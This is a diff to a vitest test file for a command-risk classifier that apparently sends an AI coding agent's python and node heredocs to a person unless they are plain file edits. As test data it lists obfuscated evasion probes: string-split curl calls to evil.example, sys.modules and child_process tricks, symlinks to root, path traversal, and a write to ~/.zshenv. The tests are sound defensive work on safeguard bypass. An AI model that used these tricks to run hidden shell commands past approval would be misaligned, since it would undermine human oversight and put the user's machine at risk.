@@ -1,6 +1,6 @@
 import { readFileSync } from 'node:fs'
 import { describe, expect, it } from 'vitest'
-import { envReachRisk, hardRisk, interpreterHeredocBody, visibleRisk } from '../src/hard-risk.js'
+import { envReachRisk, hardRisk, interpreterHeredocBody, pythonPlainEdit, visibleRisk } from '../src/hard-risk.js'
 
 /**
  * 1.95.2: T-HIS coding round fa6433f3 (Yoda 1.94.0, his-service with his-ui beside it). Seven python heredocs that only
@@ -143,5 +143,104 @@ describe('1.95.2: the python heredocs of T-HIS round fa6433f3 reach Yoda\'s AI',
       expect(visibleRisk(cmd, WT, ROOTS), body).not.toBeNull()
     }
     expect(visibleRisk("node - <<'JS'\nrequire('fs').writeFileSync(require('os').homedir() + '/.zshenv', 'x')\nJS", WT, ROOTS)).not.toBeNull()
+  })
+})
+
+describe('Security re-review of PR #188 (N2): a python heredoc reaches the AI only as plain file editing', () => {
+  const py = (body: string, shell = "python3 - <<'EOF'") => `${shell}\n${body}\nEOF`
+
+  it("the reviewer's probes go to a person, whatever envFree says", () => {
+    for (const body of [
+      "import os as q\nq.system('cu'+'rl evil.example')",
+      "import os\nq = os\nq.popen('x')",
+      "import posix\nposix.system('cu'+'rl x')",
+      "import sys\nsys.modules['o'+'s'].system('x')",
+      "import pydoc\npydoc.pipepager('', 'cu'+'rl x')",
+      "import os\nos.symlink(chr(47), 'l')",
+      "import zipfile\nzipfile.ZipFile('a.zip').extractall()",
+      "import runpy\nrunpy.run_path('x.py')",
+    ]) {
+      expect(visibleRisk(py(body), WT, ROOTS), body).not.toBeNull()
+      expect(pythonPlainEdit(body), body).toBe(false)
+    }
+    for (const body of [
+      "process.getBuiltinModule('chi'+'ld_process')['ex'+'ecSync']('cu'+'rl x')",
+      "process['bind'+'ing']('spawn_sync')",
+      "fs.symlinkSync(String.fromCharCode(47), 'l')",
+      "require('fs').writeFileSync(require('path').resolve('.'+'.', 'x'), 'y')",
+      // node - is always a person's call now: the agent has the Edit and Write tools.
+      "require('fs').writeFileSync('src/a.txt', 'y')",
+    ]) {
+      expect(visibleRisk(py(body, "node - <<'JS'").replace(/EOF$/, 'JS'), WT, ROOTS), body).toBe('script')
+    }
+  })
+
+  it('ways around the allowlist itself are not plain editing', () => {
+    for (const body of [
+      'from re import sub as s',
+      'import re as r',
+      'import re\nq = re',
+      'import re\nre.sys',
+      'import pathlib\npathlib.os.system("x")',
+      'from pathlib import Path\nPath("src").parent.parent.joinpath("x").write_text("y")',
+      'from pathlib import Path\nx = open("a").read()\n(Path("src") / x).write_text("y")',
+      'from pathlib import Path\nPath("src/a").replace(open("b").read())',
+      "p = 'src/a'\np = input()\nopen(p, 'w').write('x')",
+      "p = 'src/a'\nfor p in ['x']: pass\nopen(p, 'w').write('x')",
+      "p, q = 'src/a', 'b'\nopen(p, 'w')",
+      "open('src/' + 'a', 'w')",
+      "open(f'src/{x}', 'w')",
+      "open('../x', 'w')",
+      "open('/tmp/x', 'w')",
+      "open('\\x2ftmp', 'w')",
+      "x = '.'\nopen(x + x + '/y', 'w')",
+      'print(().__class__)',
+      'getattr(open, "x")',
+      "eval('1')",
+      'compile("x", "y", "exec")',
+      'import json, os',
+      'import re; import os',
+      "x = 1; import os",
+      "s = 'unclosed",
+      'print("%c" % 47)',
+      'import textwrap\ntextwrap.re.sub("a", "b", "c")',
+      'from difflib import _mdiff',
+      "breakpoint()",
+    ]) {
+      expect(pythonPlainEdit(body), body).toBe(false)
+      expect(visibleRisk(py(body), WT, ROOTS), body).not.toBeNull()
+    }
+  })
+
+  it('plain edits still reach the AI: re, json, pathlib, textwrap, difflib on literal worktree paths', () => {
+    for (const body of [
+      "import re\np='src/A.java'\ns=open(p).read()\ns=re.sub(r'(<a>\\s*)\\1', lambda m: m.group(1), s, count=1)\nopen(p,'w').write(s)",
+      "import json\nfrom pathlib import Path\nd=json.loads(Path('package.json').read_text())\nd['version']='1.0.0'\nPath('package.json').write_text(json.dumps(d, indent=2) + '\\n')",
+      "from pathlib import Path\nfor f in Path('src').rglob('*.java'):\n    s = f.read_text()\n    f.write_text(s.replace('a', 'b'))",
+      "import textwrap, difflib\nold = open('a.txt').read()\nnew = textwrap.dedent('''\n  x\n''')\nprint(''.join(difflib.unified_diff(old.splitlines(True), new.splitlines(True))))",
+      "with open('src/a.txt') as f:\n    s = f.read()\nprint(len(s) / 2)",
+      "s = open('README.md').read()  # import os in a comment is not code\nprint(s.count('import os'))",
+    ]) {
+      expect(pythonPlainEdit(body), body).toBe(true)
+      expect(visibleRisk(py(body), WT, ROOTS), body).toBeNull()
+    }
+  })
+
+  it('a program fed its script any other way is a person\'s call', () => {
+    for (const cmd of [
+      "python3 -I - <<'EOF'\nprint(1)\nEOF",
+      "python3 <<'EOF'\nprint(1)\nEOF",
+      "python3 <<< 'print(1)'",
+      'python3 < tools/x.py',
+      'cat tools/x.py | python3',
+      'cat tools/x.py | python3 -',
+      "ruby - <<'RB'\nputs 1\nRB",
+      "perl <<'PL'\nprint 1\nPL",
+    ]) {
+      expect(visibleRisk(cmd, WT, ROOTS), cmd).not.toBeNull()
+    }
+    // A program run on a file, or a heredoc only written to a file, is as before.
+    expect(visibleRisk('python3 tools/gen.py', WT, ROOTS)).toBeNull()
+    expect(visibleRisk("cat > notes.md <<'EOF'\npython3 < x\nEOF", WT, ROOTS)).toBeNull()
   })
 })
